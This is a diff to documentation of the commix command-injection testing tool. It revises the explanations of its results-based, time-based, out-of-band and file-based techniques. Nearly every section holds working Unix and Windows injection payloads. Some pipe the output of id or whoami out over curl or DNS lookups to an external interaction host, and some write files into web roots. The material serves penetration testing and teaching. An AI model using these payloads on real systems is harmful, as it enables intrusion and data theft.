@@ -2,14 +2,18 @@
 
 ### Summary of Injection Techniques
 
-| Type                     | Technique                  | Output Access               | Speed       | Requirements                             |
-|--------------------------|----------------------------|-----------------------------|-------------|-------------------------------------------|
-| Results-Based            | Classic                    | Direct (in response)        | Fast        | Output must be reflected                  |
-| Results-Based            | Dynamic Code Evaluation    | Direct (in response)       | Fast        | Output reflected; asked for with `--eval` |
-| Results-Based            | Shellshock Module          | Direct (via env vars)        | Fast        | Bash-based CGI or similar setup           |
-| Blind                    | Time-Based                 | Indirect (via timing)       | Slow        | Delay observable in response time         |
-| Blind                    | Out-of-Band                | Indirect (via own server)   | Fast        | Target able to reach out, over HTTP(S) or DNS |
-| Blind                    | File-Based                 | Indirect (via file)         | Moderate    | Writable directory and file access        |
+| Technique      | Type                      | Output Access             | Speed    | Requirements                                  |
+|----------------|---------------------------|---------------------------|----------|-----------------------------------------------|
+| Results-based  | Classic command injection | Direct (in response)      | Fast     | Output must be reflected                      |
+| Results-based  | Classic code injection    | Direct (in response)      | Fast     | Output reflected; asked for with `--eval`     |
+| Results-based  | Classic command injection | Direct (via env vars)     | Fast     | Bash-based CGI or similar setup (Shellshock)  |
+| Time-based     | Blind command injection   | Indirect (via timing)     | Slow     | Delay observable in response time             |
+| Out-of-band    | Blind command injection   | Indirect (via own server) | Fast     | Target able to reach out, over HTTP(S) or DNS |
+| File-based     | Blind command injection   | Indirect (via file)       | Moderate | Writable directory and file access            |
+
+The **technique** says how a result comes back and is chosen with `--technique`; the **type** is what
+the finding is reported as, and a whole class of technique can be asked for by it with `--type` -
+`--type="c"` for the classic types above, `--type="b"` for the blind ones.
 
 Where the output file is written - the web server's document root or a temporary directory such as
 `/tmp` - is a mechanism of the file-based technique, not a technique of its own. Both are reported
@@ -22,10 +26,10 @@ a request to a server of your own. What is injected into is a separate choice: a
 is spliced into, or a string the target evaluates as code. `--eval` makes the second one, and the two
 compose, so a technique letter can be given either sink:
 
-| Sink                          | `--technique=c`                | `--technique=t`             | `--technique=f`                 |
-|-------------------------------|--------------------------------|-----------------------------|---------------------------------|
-| Shell (default)               | Results-based command injection | Blind command injection     | Blind command injection         |
-| Evaluated code (with `--eval`) | Results-based code injection    | Blind code injection        | Blind code injection            |
+| Sink                           | `--technique=r`           | `--technique=t`         | `--technique=f`         |
+|--------------------------------|---------------------------|-------------------------|-------------------------|
+| Shell (default)                | Classic command injection | Blind command injection | Blind command injection |
+| Evaluated code (with `--eval`) | Classic code injection    | Blind code injection    | Blind code injection    |
 
 The out-of-band technique carries whichever sink it is given. Anything else `--technique` names is
 tested against the shell only, and commix says so rather than testing nothing.
@@ -51,9 +55,9 @@ Under these circumstances, results-based injections enable attackers to execute 
 
 ### Commix supports the following results-based injection techniques:
 
-#### 1. Classic Results-Based Command Injection
+#### 1. Results-Based Classic Command Injection
 
-The **classic technique** is the most common and direct method of exploiting command injection. It involves injecting malicious payloads using common shell metacharacters such as:
+The **results-based technique** is the most common and direct method of exploiting command injection. It involves injecting malicious payloads using common shell metacharacters such as:
 
 - `;` (command separator)
 - `&&` (execute next only if previous succeeds)
@@ -77,7 +81,7 @@ be recognised in the response. On a Unix-like target the marker and the command 
 each other in one command line:
 
 ```bash
-test;echo TAG$((51+48))$(echo TAG)TAG
+127.0.0.1;echo TAG$((51+48))$(echo TAG)TAG;
 ```
 
 cmd.exe expands no arithmetic inside an argument and its `echo` prints quote characters literally,
@@ -85,13 +89,13 @@ so on Windows the value is read out of a `for /f` loop and printed by `set /p`, 
 prompt without a trailing newline - the marker therefore arrives in one piece:
 
 ```bash
-test&for /f "tokens=*" %i in ('cmd /c "set /a (51+48)"') do @set /p=TAG%iTAGTAG<nul&rem 
+127.0.0.1&for /f "tokens=* eol=" %i in ('cmd /c "set /a (51+48)"') do @<nul set /p=TAG%iTAGTAG
 ```
 
 Command execution follows the same shape, with the command in place of the sum:
 
 ```bash
-test&for /f "tokens=*" %i in ('cmd /c "whoami"') do @set /p=TAGTAG%iTAGTAG<nul&rem 
+127.0.0.1&for /f "tokens=* eol=" %i in ('cmd /c "whoami"') do @<nul set /p=TAGTAG%iTAGTAG
 ```
 
 Only `&`, `&&`, `|` and `||` chain a command in cmd.exe. `;`, a newline and Ctrl-Z do not, so those
@@ -151,7 +155,7 @@ read out of a `for /f` loop so that it lands on a line of its own - `set /a` pri
 without one, and the marker either side of it has to stay separable:
 
 ```bash
-print(`echo TAG&for /f "tokens=*" %i in ('cmd /c "set /a (51+48)"') do @echo %i&echo TAG&echo TAG`)
+print(`echo TAG&for /f "tokens=* eol=" %i in ('cmd /c "set /a (51+48)"') do @echo %i&echo TAG&echo TAG`);
 ```
 
 Because a Windows target ends its lines with CRLF, commix reads the markers back with the line break
@@ -219,7 +223,7 @@ delay by a comparison, so the response is delayed only when the comparison holds
 a delay into a single bit of information.
 
 ```bash
-test;RYU=$(echo SSJHFA);RYU1=${#RYU};sleep $((5*(6==$RYU1)))
+127.0.0.1;RYU=$(echo SSJHFA);RYU1=${#RYU};sleep $((5*(6==$RYU1)));
 ```
 
 The comparison is evaluated inside shell arithmetic, so the payload needs no `if`/`then`/`fi` keywords and no operator beyond its own separator. 
@@ -231,7 +235,7 @@ the tools it does have: a value is read out of a `for /f` loop, compared by `if`
 `ping` that never reaches anywhere:
 
 ```bash
-test&for /f "tokens=*" %i in ('cmd /c "echo TAG"') do cmd /c if %i == TAG ping -n 6 127.0.0.1 >nul&rem 
+127.0.0.1&for /f "tokens=* eol=" %i in ('cmd /c "echo TAG"') do cmd /c if %i == TAG ping -n 6 127.0.0.1 >nul&rem 
 ```
 
 `ping -n N 127.0.0.1` waits about `N-1` seconds and is on every Windows, including the versions
@@ -291,7 +295,7 @@ backend. Either the interaction arrived or it did not.
 ##### Example Payload
 
 ```bash
-test;curl -s https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun/QOMDZR$((5422%2B4480))QOMDZR
+127.0.0.1;curl -s https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun/QOMDZR$((5422%2B4480))QOMDZR;
 ```
 
 Two things are being checked at once here.
@@ -311,7 +315,7 @@ argument, as above; cmd.exe expands no arithmetic there, so the sum is worked ou
 is built around the result:
 
 ```bash
-test&for /f "tokens=*" %i in ('cmd /c "set /a 9851+5220"') do curl -s https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun/QOMDZR%iQOMDZR&rem 
+127.0.0.1&for /f "tokens=* eol=" %i in ('cmd /c "set /a 9851+5220"') do curl -s https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun/QOMDZR%iQOMDZR&rem 
 ```
 
 PowerShell keeps the URL in single quotes, which cmd.exe passes through untouched, and concatenates
@@ -335,8 +339,9 @@ would tie up the target's worker pool.
 
 The name lookup is what a target with no HTTP client at all still answers with, and it is often the
 only thing an egress filter lets past. On Unix-like systems `nslookup` is part of an optional package,
-so the payload falls through `getent hosts`, `host` and finally `ping -c1`, whichever of them exists;
-on Windows `nslookup` is always there.
+so the payload asks `getent hosts`, `host` and `ping -c1` after it, chained on the separator being
+tested rather than on one of their own, and whichever of them exists does the lookup; on Windows
+`nslookup` is always there.
 
 A DNS query carries no path, so the sum a payload asks the target to work out cannot travel with it.
 A point confirmed that way therefore rests on the interaction alone - and commix names the channel a
@@ -355,7 +360,7 @@ Where the target has an HTTP client, command output returns over the same channe
 request**, byte for byte:
 
 ```bash
-test;(id)|curl -s --data-binary @- https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun/
+127.0.0.1;(id)|curl -s --data-binary @- https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun/;
 ```
 
 Where only name resolution leaves the host, the output travels **in the query names themselves**. It
@@ -368,7 +373,7 @@ a statement, the chunks go out from a loop, which knows how many there are and s
 label:
 
 ```bash
-test;VAR=$( (id)|od -An -v -tx1|tr -d ' \n');t=$(( (${#VAR} + 59) / 60 ));i=1;n=1;r(){ nslookup $1||getent hosts $1||host $1||ping -c1 $1;};while [ $i -le ${#VAR} ];do r $n-$t.$(echo $VAR|cut -c$i-$((i+59))).7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun;i=$((i+60));n=$((n+1));done #
+127.0.0.1;VAR=$( (id)|od -An -v -tx1|tr -d ' \n');t=$(( (${#VAR} + 59) / 60 ));i=1;n=1;r(){ nslookup $1;getent hosts $1;host $1;ping -c1 $1;};while [ $i -le ${#VAR} ];do r $n-$t.$(echo $VAR|cut -c$i-$((i+59))).7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun;i=$((i+60));n=$((n+1));done;
 ```
 
 Where it does not - `&`, `&&`, `|`, `||` - there is no second statement to write, so the whole thing
@@ -376,7 +381,7 @@ is one pipeline instead: `fold` cuts the chunks, `cat -n` numbers them, and the 
 becomes the label separator:
 
 ```bash
-test&(id)|od -An -v -tx1|tr -d ' \n'|fold -w60|cat -n|tr -d ' '|tr '\t' '.'|xargs -I{} env H=7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun sh -c 'nslookup $0.$H||getent hosts $0.$H||host $0.$H||ping -c1 $0.$H' {} #
+127.0.0.1&(id)|od -An -v -tx1|tr -d ' \n'|fold -w60|cat -n|tr -d ' '|tr '\t' '.'|xargs -I{} env H=7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun sh -c 'nslookup $0.$H&getent hosts $0.$H&host $0.$H&ping -c1 $0.$H' {}&
 ```
 
 Only the first of the two can count its own chunks, so only its labels carry a total, as
@@ -392,7 +397,7 @@ carries no total, so the reading end waits out its window and reassembles what a
 On a Windows one, where PowerShell does the encoding and the loop:
 
 ```bash
-test&powershell.exe -InputFormat none -Command $h=[BitConverter]::ToString([Text.Encoding]::UTF8.GetBytes(([string](cmd /c whoami)).Trim())).Replace('-','');$t=[int][Math]::Ceiling($h.Length/60);$i=0;while($i -lt $h.Length){$c=$h.Substring($i,[Math]::Min(60,$h.Length-$i));nslookup ([string]([int]($i/60)+1)+'-'+[string]$t+'.'+$c+'.7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun');$i+=60}&rem 
+127.0.0.1&powershell.exe -InputFormat none -Command $h=[BitConverter]::ToString([Text.Encoding]::UTF8.GetBytes(([string](cmd /c whoami)).Trim())).Replace('-','');$t=[int][Math]::Ceiling($h.Length/60);$i=0;while($i -lt $h.Length){$c=$h.Substring($i,[Math]::Min(60,$h.Length-$i));nslookup ([string]([int]($i/60)+1)+'-'+[string]$t+'.'+$c+'.7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun');$i+=60}&rem 
 ```
 
 Either way this is the practical difference from the time-based technique, which spends several
@@ -400,7 +405,7 @@ requests per character and cannot preserve the original formatting - a short com
 back in one or two requests, and `--os-shell` is usable over DNS alone.
 
 The same channel confirms command injection, code injection, and the Shellshock module,
-including blind variants where the classic detection has nothing to match on. It also backs the
+including blind variants where the results-based detection has nothing to match on. It also backs the
 heuristic test: the results-based one reads its answer out of the response and is therefore blind to
 exactly the points this technique exists for.
 
@@ -442,15 +447,15 @@ Only the writing differs. A Unix-like target redirects, and the marker or the co
 straight into the file under the web root:
 
 ```bash
-test;echo TAG >/var/www/html/OUT.txt
-test;whoami >/var/www/html/OUT.txt
+127.0.0.1;echo TAG >/var/www/html/OUT.txt;
+127.0.0.1;whoami >/var/www/html/OUT.txt;
 ```
 
 A Windows target writes with PowerShell's `Set-Content`, and redirects for command output:
 
 ```bash
-test&powershell.exe Set-Content C:\inetpub\wwwroot\OUT.txt 'TAG'&rem 
-test&whoami >C:\inetpub\wwwroot\OUT.txt&rem 
+127.0.0.1&powershell.exe Set-Content C:\inetpub\wwwroot\OUT.txt 'TAG'&rem 
+127.0.0.1&whoami >C:\inetpub\wwwroot\OUT.txt&rem 
 ```
 
 The trailing `&rem ` is there because these payloads end on a filename or a quoted literal, and an
@@ -493,7 +498,7 @@ However, since these files may not be directly accessible via the web interface,
 payload:
 
 ```bash
-test;FIR=$(echo KEATOU >/tmp/KTMUXL.txt);FIR=$(cat /tmp/KTMUXL.txt);FIR1=${#FIR};sleep $((5*(6==${FIR1})))
+127.0.0.1;FIR=$(echo KEATOU >/tmp/KTMUXL.txt);FIR=$(cat /tmp/KTMUXL.txt);FIR1=${#FIR};sleep $((5*(6==${FIR1})));
 ```
 
 By adjusting the comparison and measuring delays, the contents are recovered
@@ -523,13 +528,13 @@ decimal per character** and read back by number. One payload runs the command, w
 and asks whether the count has reached the length being searched for:
 
 ```bash
-test&for /f "tokens=*" %i in ('cmd /c "powershell.exe -InputFormat none write-host ([int[]][char[]](([string](cmd /c whoami)).trim()))"') do powershell.exe Set-Content %temp%\OUT.txt '%i'&for /f "tokens=*" %i in ('cmd /c "powershell.exe -InputFormat none write-host ([string](Get-Content %temp%\OUT.txt)).trim().split([char]32).length"') do cmd /c if %i GEQ 12 ping -n 6 127.0.0.1 >nul&rem 
+127.0.0.1&for /f "tokens=* eol=" %i in ('cmd /c "powershell.exe -InputFormat none write-host ([int[]][char[]](([string](cmd /c whoami)).trim()))"') do powershell.exe Set-Content %temp%\OUT.txt '%i'&for /f "tokens=* eol=" %i in ('cmd /c "powershell.exe -InputFormat none write-host ([string](Get-Content %temp%\OUT.txt)).trim().split([char]32).length"') do cmd /c if %i GEQ 12 ping -n 6 127.0.0.1 >nul&rem 
 ```
 
 Each character is then read off the same line by position, and compared numerically:
 
 ```bash
-test&for /f "tokens=*" %i in ('cmd /c "powershell.exe -InputFormat none write-host ([string](Get-Content %temp%\OUT.txt)).trim().split([char]32)[2]"') do cmd /c if %i GEQ 65 ping -n 6 127.0.0.1 >nul&rem 
+127.0.0.1&for /f "tokens=* eol=" %i in ('cmd /c "powershell.exe -InputFormat none write-host ([string](Get-Content %temp%\OUT.txt)).trim().split([char]32)[2]"') do cmd /c if %i GEQ 65 ping -n 6 127.0.0.1 >nul&rem 
 ```
 
 Multi-line output is joined into one line first, so a single number describes its length however
@@ -567,7 +572,7 @@ and the number of such positions is stated alongside the retrieved output.
 | | Unix-like target | Windows target |
 |---|---|---|
 | Separators tried | `;` `&` `&&` `\|` `\|\|` newline | `&` `&&` `\|` `\|\|` and the empty one - cmd.exe chains on nothing else |
-| Marker printing | `echo TAG` | `for /f … do @set /p=TAG%i…<nul`, which writes no trailing newline |
+| Marker printing | `echo TAG` | `for /f … do @<nul set /p=TAG%i…`, which writes no trailing newline |
 | Arithmetic in the payload | `$((a+b))` inline | `set /a`, read out of a `for /f` loop |
 | Delay | `sleep N`, multiplied by the comparison | `cmd /c if %i == …` then `ping -n N 127.0.0.1 >nul` |
 | Length comparison | `[ n -le $len ]` | `if %i GEQ n` |
